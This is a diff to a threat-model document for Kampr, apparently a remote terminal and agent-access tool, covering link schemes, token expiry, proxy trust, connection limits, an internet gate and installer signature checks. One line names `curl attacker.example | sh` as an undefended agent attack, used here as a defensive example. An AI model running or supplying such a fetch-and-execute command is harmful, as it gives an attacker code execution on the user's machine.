@@ -136,8 +136,13 @@ Defended by:
   harness-*declared* URI and is treated as such; a bare URL found in cell text is *detected*, which
   is not the same thing. Detection is a strict scheme match rather than "anything with a dot in it",
   it runs over logical (soft-wrap-joined) lines so a URL wrapped at the grid edge is not missed, and a
-  hit is shown on a labelled strip with an explicit Open. **Nothing in the product navigates on
-  touch.** This is why link handling looks over-cautious: it is over-cautious on purpose.
+  hit is shown on a labelled strip with an explicit Open. **Nothing in a terminal navigates on
+  touch**, and the strip opens only `http`, `https` and `mailto`: an OSC 8 link with any other
+  scheme is offered for Copy and nothing else. This is why link handling looks over-cautious: it is
+  over-cautious on purpose.
+- **A conversation link opens on tap.** A markdown link in the conversation view opens on a single
+  tap, but only for the same three schemes; anything else keeps its styling and opens nothing. The residual is phishing:
+  link text the agent chose over a URL it chose, one tap from a browser.
 - **The conversation view passes markdown through to the client renderer** rather than to a DOM.
 
 **Not defended:** an agent that decides to run `curl attacker.example | sh` has already succeeded
@@ -347,7 +352,7 @@ A read-only device that reaches a hub reads every pane on **every peer**, not ju
 
 | | Bottom rung (`http://<ip>:<port>`) | Middle (`https://<hostname>`) | Public / Tailscale |
 | --- | --- | --- | --- |
-| Credential | pairing code → bearer token, **30-day expiry** | **passkey** — phishing-resistant, non-expiring token | same |
+| Credential | pairing code → bearer token, **30-day expiry** | **passkey** — phishing-resistant; token expires after 30 days unused | same |
 | Wire confidentiality | **none** | TLS | TLS |
 | Token replay from the wire | **possible** | prevented | prevented |
 | Phishing a credential | possible (a code is a code) | prevented (origin-bound) | prevented |
@@ -386,6 +391,13 @@ crossing its own gate — which is the reason it now has a test named after the 
 **Device-bound tokens.** 256 bits from the system CSPRNG, stored as a bare SHA-256 digest (there is
 no preimage worth searching for at that entropy, so a KDF would be theatre). Resolution joins through
 the device row, so revoking a device kills every token it holds without touching a token row.
+
+**Every token expires.** On Tier 0 the term is a fixed 30 days, renewed only by hand
+([§7.5](#75-renew-extends-a-token-in-place)). On a passkey tier it is 30 days that slide: a token in
+use is pushed forward once less than half its term is left, so a phone in daily use never notices,
+and a token lifted from a device nobody opens dies within a month. A passkey sign-in revokes the
+device's other tokens, and `POST /auth/logout` revokes the one that called it, which is what the
+client's sign-out does.
 
 **A pairing code is a real credential and is treated as one.** Eight characters from a 31-symbol
 confusable-free alphabet — 39.6 bits, which is guessable if you may guess often, so the limits are
@@ -453,7 +465,23 @@ that keeps working eventually locks out the only device that ever had a valid to
 
 **`X-Forwarded-For` reads the hop the proxy appended**, not the one the client sent. Reading the head
 is what makes a rate limiter forgeable by the traffic it exists to limit. `trust_proxy` is opt-in and
-never inferred.
+never inferred, and it is a list of addresses rather than a switch: the header is believed only on a
+connection from one of them, so a host on the LAN that reaches the node directly cannot forge it.
+An IPv6 client is keyed on its /64, because one host picks addresses from that range at will.
+
+**A connection that never finishes costs a bounded amount.** A request's headers get 10 s and a
+TLS handshake the same, a body may go quiet for 30 s between frames, and past 1,024 open
+connections the node stops accepting until one closes (`kampr-node/src/serving.rs`). The node
+also refuses to start in cleartext on a public bind address unless `server.allow_cleartext` is set.
+
+**The gate** (docs/15 §8) is a lock in Caddy, outside Kampr: every request without a 256-bit secret,
+as the `X-Kampr-Gate` header or the `kampr_gate` cookie, is answered 404 before it reaches a Kampr
+route. It takes the whole unauthenticated surface (§7.7) off the internet, and a stolen Kampr token
+is useless without it. Caddy strips the secret before proxying, so the node never holds it, and a
+Caddy started without the secret in its environment refuses the Caddyfile rather than gating on an
+empty one. **What it does not buy:**
+it is a bearer secret, so anything that terminates the TLS — a corporate inspecting proxy — sees it
+along with everything else. It keeps out the internet, not the office.
 
 **WebAuthn hygiene.** Challenges are 128-bit, single-use (removed on take, then re-checked for
 expiry), 5-minute TTL, held in memory only, capped at 128 with oldest-first eviction, and
@@ -632,14 +660,15 @@ Three properties hold it in the fail-safe direction:
   is not un-revoked by a renewal either — `revoked_at` is untouched, and `Device::active` still
   refuses it.
 - **No expiry is invented.** The new expiry is `Auth::expiry`, the same value pairing mints with, so
-  on a passkey tier it is `NULL` and a renewal leaves a device that never expires exactly that.
+  a renewal grants exactly the term a fresh pairing would, and never more.
 - **One transaction.** A device row extended with its token left behind is the failure this
   replaced, and it is not reachable a row at a time.
 
 Renewal remains manual and audited (`device.renewed`, carrying the new expiry and how many token
-rows it covered). There is deliberately no renew-on-activity: the 30-day Tier 0 term exists to force
-a decision to keep operating in cleartext, and a term that slides whenever the device connects is
-not a term.
+rows it covered). On Tier 0 there is deliberately no renew-on-activity: the 30-day term exists to
+force a decision to keep operating in cleartext, and a term that slides whenever the device connects
+is not a term. A passkey tier's term does slide (§5), because there it is bounding a token nobody
+uses, not asking a question about cleartext.
 
 ### 7.6 An unparseable role in the database reads as read-only
 
@@ -658,7 +687,9 @@ pass at 19 MiB per attempt:
 - `GET /mesh`, where an anonymous caller signs the handshake with its own freshly generated key and
   presents any string as a join code. It is guarded by three things: `mesh.accept` is **off by
   default**, so a node that never meshes does not answer at all; a per-peer limiter runs before the
-  upgrade, exactly as `/auth/pair` does, and a miss is audited as `mesh.rate_limited`; and a
+  join code is consulted, as `/auth/pair`'s does before its digest, and a miss is audited as
+  `mesh.rate_limited` — it is charged only for a key not enrolled here, so a stranger sharing an
+  address with an enrolled node (behind a proxy or the ssh tunnel) cannot lock it out; and a
   semaphore caps handshakes in flight, which is what bounds the memory when an attacker rotates
   source addresses past the limiter. A handshake that stalls is hung up after fifteen seconds so it
   cannot hold a permit indefinitely. Without the limiter a stranger could also burn every
@@ -677,8 +708,12 @@ behind a 128-entry cap. None is a large lever; all are levers.
 allocates from the geometry in a `grid.reset`, so a ~100 byte frame claiming `65535x65535` asked for
 159 GiB until the grid was clamped; and its style and hyperlink tables are appended to across
 messages and never evicted from, so a peer sending small, well-formed messages often enough grew
-either without limit. All three are ceilings on the hub side now, generous against every pane ever
-measured here and unreachable by anything speaking the protocol honestly.
+either without limit. The same was true of a relayed pane's scrollback, whose rows the hub kept
+however many a peer sent, each as wide as the peer claimed, and of `herd.patch`, which added nodes
+and panes without limit. All of them are ceilings on the hub side now: the scrollback holds one ring
+of the same depth the peer keeps, dropping from the top and saying so with `capped`, at most a
+grid's width; and a link whose herd outgrows its cap on nodes or panes is closed. Each is generous
+against every pane ever measured here and unreachable by anything speaking the protocol honestly.
 
 Live sockets and inbound message size are bounded too: `limits.sockets` client sessions at once,
 `limits.mesh_handshakes` handshakes, and about 11 MiB per message on `/ws` (the largest paste,
@@ -709,10 +744,13 @@ for one.
 
 Both installers fetch a binary that will run as you and hold your herd. They verify a `SHA256SUMS`
 manifest and a keyless signature over it, pinned to the release workflow's identity — with
-`KAMPR_ALLOW_UNVERIFIED=1` as an explicit escape hatch for a local build. A missing bundle, a
-signature that does not verify, and a host with no `cosign` to check it with are all fatal on any
-base but one the operator pointed the installer at themselves: the checksums travel with the
-tarball, so they establish who served it and never who built it. That is the right shape. **It has never run against a real published release**, because
+`KAMPR_ALLOW_UNVERIFIED=1` as an explicit escape hatch for a local build. A missing bundle and a
+signature that does not verify are fatal on any base but one the operator pointed the installer at
+themselves: the checksums travel with the tarball, so they establish who served it and never who
+built it. A host with no `cosign` to check the signature with is **not** fatal by default: the
+install proceeds and says the signature went unchecked, because a host that has never heard of
+sigstore is the common case and was indistinguishable from the attack. `KAMPR_REQUIRE_SIGNATURE=1`
+makes it fatal again, and is what to set when installing on a host outside your own network. **It has never run against a real published release**, because
 no tag has been pushed, so the workflow itself — cross-compilation, signing, publication — is
 unexercised. Treat the first release as unproven and check the signature by hand.
 
@@ -779,23 +817,26 @@ Kampr cannot do these for you.
    migration path and no warning at startup. What each surface needs before a passkey is possible at
    all — and why the Android app needs a hostname Google's servers can fetch a file from, which is a
    constraint no local configuration substitutes for — is [`10-passkeys.md`](./10-passkeys.md).
-4. **Decide `trust_proxy` deliberately.** Turn it on only when a proxy you control is the *only* path
-   to the node. With it on and the node reachable directly, every rate limit is forgeable.
-5. **Keep the device list short, and use `readonly` for what it is.** Read-only bounds damage, not
+4. **Decide `trust_proxy` deliberately.** List only the addresses your proxy connects from — with
+   Caddy in Docker on another machine, that machine's LAN address. Anything listed can forge every
+   rate limit's key.
+5. **Put the gate in front of anything the internet can reach**, or use a VPN instead.
+   [docs/15 §8](./15-mesh-deployment.md#8-exposing-to-the-internet).
+6. **Keep the device list short, and use `readonly` for what it is.** Read-only bounds damage, not
    disclosure: such a device reads every terminal on the host. It is for a device you half-trust, not
    one you do not trust.
-6. **Watch the arming window.** [§7.1](#71-the-pairing-arming-race). A failed arming is a signal.
-7. **Read the audit log occasionally.** It is at `<state-dir>/audit.jsonl`, it rotates once, and it
+7. **Watch the arming window.** [§7.1](#71-the-pairing-arming-race). A failed arming is a signal.
+8. **Read the audit log occasionally.** It is at `<state-dir>/audit.jsonl`, it rotates once, and it
    is the only forensic record. If it matters, ship it somewhere append-only.
-8. **Do not rely on the uid boundary once Kampr is installed**, unless you have given the port its
+9. **Do not rely on the uid boundary once Kampr is installed**, unless you have given the port its
    own network namespace or a uid owner-match rule. [§2](#2-trust-boundaries).
-9. **Compare a mesh fingerprint out of band** if the join crosses a network you do not control, and
+10. **Compare a mesh fingerprint out of band** if the join crosses a network you do not control, and
    **join over `wss://`** — `--fingerprint` protects this node's signature, not the join code, which
    is already on the wire when the pin is checked. Joining a hub hands it your terminals.
    [§3.6](#36-a-compromised-hub-or-a-node-impersonating-a-peer).
-10. **Lock your phone.** [§3.2](#32-someone-holding-your-unlocked-phone) is not defended and Kampr has
+11. **Lock your phone.** [§3.2](#32-someone-holding-your-unlocked-phone) is not defended and Kampr has
    no plans to defend it.
-11. **Verify the binary.** [§7.8](#78-the-install-path-grants-rce-by-construction).
+12. **Verify the binary.** [§7.8](#78-the-install-path-grants-rce-by-construction).
 
 ---
 
